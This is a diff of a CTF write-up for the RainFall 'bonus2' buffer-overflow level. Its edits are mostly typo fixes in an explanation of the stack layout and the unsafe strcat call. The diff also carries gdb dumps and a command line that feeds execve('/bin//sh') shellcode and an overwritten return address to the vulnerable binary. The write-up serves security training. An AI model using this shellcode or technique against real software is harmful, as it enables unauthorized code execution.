@@ -32,7 +32,7 @@ Dump of assembler code for function main:
    [...]
 End of assembler dump.
 ```
-After allocation of 160 bytes on stack frame, at line `main+49` space to store copied arguments on stack is setted to 0.
+After allocation of 160 bytes on stack frame, at line `main+49` space to store copied arguments on stack is set to 0.
 `rep stos` (from repeat store string) operation writes the value in `eax` (DWORD) starting by the address pointed to by `edi`, `ecx` 19 times (76 bytes in total)
 ```gdb
 gdb-peda$
@@ -54,9 +54,9 @@ EFLAGS: 0x200246 (carry PARITY adjust ZERO sign trap INTERRUPT direction overflo
    0x8048558 <main+47>:	mov    ecx,edx
 => 0x804855a <main+49>:	rep stos DWORD PTR es:[edi],eax
 ```
-The binary contains two user defined functions and four system functions. Among the `strcat()` is know for security-sensivity.
-Greeting message lays on `0xbffff5a0` and savec EIP on `0xbffff5ec`.
-If global variable `language` is not setted to fi or nl, it will not be possible to overwrite whole word `0xbffff56c`
+The binary contains two user defined functions and four system functions. Among the `strcat()` is know for security-sensitivity.
+Greeting message lays on `0xbffff5a0` and savec `EIP` on `0xbffff5ec`.
+If global variable `language` is not set to **fi** or **nl**, it will not be possible to overwrite whole word `0xbffff56c`
 ```gdb
 Breakpoint 1, 0x0804851c in greetuser ()
 gdb-peda$ x/32wx 0xbffff520
@@ -66,6 +66,8 @@ gdb-peda$ x/32wx 0xbffff520
 0xbffff550:	0x42424242	0x42424242	0x42424242	0x42424242
 0xbffff560:	0x42424242	0x42424242	0x42424242	0x08004242
 ```
+
+Exploit and log on to the next level.
 ```sh
 bonus2@RainFall:~$ LANG=fi /home/user/bonus2/bonus2 $(python -c "print('\x90'*17 + '\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\xb0\x0b\xcd\x80')")  $(python -c "import struct; print('B'*18 + struct.pack('I', 0xbffff5b0))")
 Hyvää päivää �����������������1�Ph//shh/bin��PS��
